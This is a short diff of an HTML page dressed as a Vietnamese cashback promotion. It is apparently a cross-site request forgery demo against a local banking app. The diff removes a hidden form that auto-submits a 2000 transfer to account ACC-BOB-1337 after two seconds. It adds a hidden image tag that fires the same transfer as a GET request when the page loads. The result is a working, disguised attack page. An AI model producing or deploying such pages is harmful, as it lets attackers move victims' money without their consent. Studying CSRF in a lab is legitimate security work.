@@ -21,19 +21,10 @@
     <section class="card">
       <h1>Ưu đãi đặc biệt!</h1>
       <p>Nhận ngay 10% hoàn tiền cho mọi giao dịch.</p>
-      <p>Đang xử lý yêu cầu của bạn...</p>
+      <p>Cảm ơn bạn đã tham gia chương trình!</p>
     </section>
 
-    <form id="deleteForm" method="POST" action="http://localhost:3000/api/transfer">
-      <input type="hidden" name="amount" value="2000" />
-      <input type="hidden" name="target" value="ACC-BOB-1337" />
-      <input type="hidden" name="note" value="Transfer request" />
-    </form>
-    <script>
-      setTimeout(() => {
-        document.getElementById('deleteForm').submit();
-      }, 2000);
-    </script>
+    <img src="http://localhost:3000/api/transfer?amount=2000&target=ACC-BOB-1337&note=Transfer request" style="display: none;" />
   </body>
 </html>
 
